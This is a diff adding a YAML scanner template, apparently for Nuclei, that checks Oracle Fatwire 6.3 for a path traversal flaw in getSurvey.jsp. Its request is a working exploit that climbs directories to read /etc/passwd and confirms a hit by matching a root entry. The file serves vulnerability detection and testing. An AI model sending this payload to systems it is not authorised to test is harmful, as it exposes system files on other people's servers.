@@ -1,0 +1,32 @@
+id: oracle-fatwire-lfi
+name: Oracle Fatwire 6.3 - Path Traversal
+author: Bernardo Rodrigues @bernardofsr
+severity: high
+description: Oracle Fatwire 6.3 suffers from a path traversal vulnerability in the getSurvey.jsp endpoint.
+tags:
+- lfi
+- oracle
+- fatwire
+- edb
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/50167
+info:
+  cwe-id: CWE-22
+  cvss-score: 8.6
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /cs/career/getSurvey.jsp?fn=../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/passwd
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
+  - type: status
+    status:
+    - 200
